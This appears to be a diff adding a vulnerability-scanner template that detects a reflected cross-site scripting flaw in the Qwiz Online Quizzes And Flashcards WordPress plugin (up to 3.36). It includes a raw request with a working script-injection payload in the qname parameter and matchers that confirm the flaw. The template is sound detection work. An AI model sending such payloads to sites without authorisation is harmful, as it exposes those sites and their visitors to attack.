@@ -1,0 +1,38 @@
+id: wp-qwiz-online-xss
+name: Qwiz Online Quizzes And Flashcards <= 3.36 - Cross-Site Scripting
+author: r3Y3r53
+severity: medium
+description: The qname, i_qwiz, session_id and username parameters passed to the registration_complete.php file are affected by XSS issues.
+tags:
+- wordpress
+- wp-plugin
+- wp
+- wpscan
+- packetstorm
+- qwiz-online-quizzes-and-flashcards
+- xss
+- vuln
+- nuclei
+references:
+- https://wpscan.com/vulnerability/d3c10f69-87b6-43fd-bcbc-c2d35b683ff4
+- https://packetstormsecurity.com/files/154403/
+- https://wordpress.org/plugins/qwiz-online-quizzes-and-flashcards/
+info:
+  remediation: Fixed in version 3.37
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /wp-content/plugins/qwiz-online-quizzes-and-flashcards/registration_complete.php?&qname=%3C/script%3E%3Cscript%3Ealert(document.domain)%3C/script%3E HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains_all(body, "quizzes/flashcard", "</script><script>alert(document.domain)</script>")
